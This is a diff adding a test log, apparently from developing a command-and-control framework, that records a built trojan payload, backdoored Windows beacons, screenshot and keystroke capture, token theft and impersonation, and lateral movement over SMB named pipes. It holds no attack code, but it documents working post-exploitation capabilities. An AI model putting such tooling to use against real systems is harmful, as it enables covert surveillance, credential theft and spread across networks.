@@ -1,0 +1,120 @@
+===== 8.1 环境：worker 台账（探活后） =====
+listener xuantong-http spec= http/v1 online= True features= ['builder_v1', 'console_v1', 'lateral_v1'] version= 2.0.0
+file xuantong-file spec= file/v3 online= True features= ['cred_handshake_v1', 'fs_proto_v2', 'cred_store_v1'] version= 2.0.0
+pty xuantong-pty spec= pty/v1 online= True features= ['dp_key_v1'] version= 1.0.0
+nc xuantong-nc spec= nc/v1 online= True features= None version= 1.0.0
+proxy xuantong-proxy spec= proxy/v1 online= True features= None version= 1.0.0
+
+===== 8.1 监听器探活 =====
+{"code":200,"data":{"detail":"{\"system\":{\"available\":true,\"os\":\"Ubuntu 26.04.1 LTS\",\"arch\":\"amd64\",\"cpu_cores\":4,\"threads\":4,\"mem_total\":3350,\"mem_used\":762,\"load1\":0.25,\"disk_used\":34.2,\"disk_total\":98,\"uptime_seconds\":350064}}","host_count":4,"kind":"listener","name":"xuantong-http","spec":"http/v1","task_count":0,"uptime_seconds":1730,"version":"2.0.0"},"message":"节点在线"}
+===== 8.1 新产物 =====
+payload = trojan
+filename = 1795867219634778472.exe
+object_key = 5999a1d5-9950-4156-8ee9-448455b5c7ac
+size = 6.18 MB
+size_bytes = 6482944
+sha256 = 07a2aed2faf4ab6e3ce9b33ad33357f06ee78e8a0b1837367d4f25e452c2ea74
+payload_salt = ea7a20d2f6973a98809811bd4cf99c45
+master_sha256=4ed797cc581e788bd7dc71fa893a7a6d529cb406d4fc159161f57cadfc42e903
+listener_sha256=ac339d4cb2e92fffe8b36e203e0f2d6824e153f3d2a1d41a5a5093cd916f0c99
+payload_file_sha256=07a2aed2faf4ab6e3ce9b33ad33357f06ee78e8a0b1837367d4f25e452c2ea74
+
+===== 8.2 直连新后门主机（无参数 hostinfo） =====
+id = 9a5b3e4d59eb8c4e915b2a154a3b4ef0
+hostname = WIN-1BRV0QGD3AI
+username = WIN-1BRV0QGD3AI\Administrator
+os_type = windows
+cpu = amd64
+local_ip = 未知
+remote_ip = 192.168.178.1
+current_process = 1740
+sleep_time = 10
+online = True
+entry = direct
+alive_time = 1795867860
+caps = proc_inject_v1,proc_clone_v1,proc_list_v2,proc_kill_v1,http_profile_v2,sched_v1,dp_key_v1,file_cred_v1,proxy_stream_key_v1,data_cipher_v3,file_proto_v2,lateral_parent_v1,lateral_tcp_v1,lateral_smb_v1,lateral_exec_psexec_v1,token_ops_v1
+
+task_time 1795867462 summary 插件（bof/go） 参数 4 字节
+user   : WIN-1BRV0QGD3AI\Administrator (toWideChar roundtrip 29 wide chars)
+host   : WIN-1BRV0QGD3AI
+pid    : 1740
+session: 0
+pipe   : (direct beacon, no lateral pipe)
+
+---
+task_time 1795867472 summary 插件（bof/go） 参数 4 字节
+user   : WIN-1BRV0QGD3AI\Administrator (toWideChar roundtrip 29 wide chars)
+host   : WIN-1BRV0QGD3AI
+pid    : 1740
+session: 0
+pipe   : (direct beacon, no lateral pipe)
+selftest: emitting screenshot (68 bytes) and keystrokes
+[VB-SCREENSHOT:png-base64 len=68]iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR4nGNgAAIAAAUAAXpeqz8AAAAASUVORK5CYII=[/VB-SCREENSHOT]
+notepad.exe
+selftest-keystrokes-123
+
+---
+task_time 1795867495 summary 插件（bof/go） 参数 4 字节
+user   : WORKGROUP\WIN-1BRV0QGD3AI$ (toWideChar roundtrip 26 wide chars)
+host   : WIN-1BRV0QGD3AI
+pid    : 1740
+session: 0
+pipe   : (direct beacon, no lateral pipe)
+
+---
+task_time 1795867531 summary 插件（bof/go） 参数 4 字节
+user   : WIN-1BRV0QGD3AI\Administrator (toWideChar roundtrip 29 wide chars)
+host   : WIN-1BRV0QGD3AI
+pid    : 1740
+session: 0
+pipe   : (direct beacon, no lateral pipe)
+
+---
+task_time 1795867834 summary 插件（bof/go）
+BOF 加载失败：符号：未解析符号 "BeaconDefinitelyMissing": 后门加载器未提供 BeaconDefinitelyMissing，旧版后门需重新编译部署
+---
+
+===== 8.3 selftest 回调（截图/键击） =====
+task_time: 1795867472
+declared_len: 68 decoded_len: 68 md5: c5af1d0eb19ee8b9d16078c7a855efe5
+md5_expected:c5af1d0eb19ee8b9d16078c7a855efe5 match: True
+is_png: True
+keystrokes: True True
+result_has_literal_base64: True
+
+===== 8.4 0xB9 steal/revert 与 BOF 用户名联动 =====
+1795867004 | steal|428 | 已窃取并模拟 PID 428 的令牌（前一个模拟已替换）
+1795867007 | status | 当前身份：PID 428 的令牌（steal）
+1795867038 | revert | 已恢复进程自身身份
+1795867492 | steal|428 | 已窃取并模拟 PID 428 的令牌：WORKGROUP\WIN-1BRV0QGD3AI$（前一个模拟已替换）
+1795867495 | status | 当前身份：WORKGROUP\WIN-1BRV0QGD3AI$（steal）
+1795867529 | revert | 已恢复进程自身身份
+
+1795867495 | user   : WORKGROUP\WIN-1BRV0QGD3AI$ (toWideChar roundtrip 26 wide chars)
+1795867531 | user   : WIN-1BRV0QGD3AI\Administrator (toWideChar roundtrip 29 wide chars)
+1795867834 |
+
+===== 8.5 横向 SMB 叶子（入口/管道名） =====
+id= 31d45f991f65e1e7f101f4d60f901339 entry= lateral username= NT AUTHORITY\SYSTEM current_process= 2912 online= True
+lateral= {"link_id": "353994d30831e5d618015ac47e888357", "parent_host_id": "6617b8a3d55db2ae1eba657944c8c3d6", "root_host_id": "6617b8a3d55db2ae1eba657944c8c3d6", "depth": 1, "transport": "smb", "direction": "bind", "parent_addr": "\\\\192.168.124.47\\pipe\\xtbof8x519628", "state": "active"}
+task_time 1795867586
+user   : WORKGROUP\WIN-1BRV0QGD3AI$ (toWideChar roundtrip 26 wide chars)
+host   : WIN-1BRV0QGD3AI
+pid    : 2912
+session: 0
+pipe   : \\.\pipe\xtbof8x519628
+
+
+===== 8.6 升级前后门加载引用新 API 的 BOF =====
+id= 6617b8a3d55db2ae1eba657944c8c3d6 hostname= dev-PC online= True current_process= 448 alive_time= 1795867862
+task_time 1795867607
+BOF 加载失败：符号：未解析符号 "__imp_BeaconGetUserName": 未在系统 DLL 中找到符号
+
+===== 8.6 补充：新加载器对不存在 Beacon 符号的可读错误 =====
+task_time 1795867834
+BOF 加载失败：符号：未解析符号 "BeaconDefinitelyMissing": 后门加载器未提供 BeaconDefinitelyMissing，旧版后门需重新编译部署
+
+===== 横向投递台账 =====
+353994d30831e5d618015ac47e888357 6617b8a3d55db2ae1eba657944c8c3d6 31d45f991f65e1e7f101f4d60f901339 offline \\192.168.124.47\pipe\xtbof8x519628
+52af03a063e510943878382fc37406e6 6617b8a3d55db2ae1eba657944c8c3d6 8d35260c431a5c695402da8915876e84 offline \\192.168.124.47\pipe\xtcred04959fd8
+6929e15e0002e4307075aa4a4f2dceb6 6617b8a3d55db2ae1eba657944c8c3d6 28358b68b965bc17d03a5b618ee1e9ed offline \\192.168.124.47\pipe\xtpdemo1128
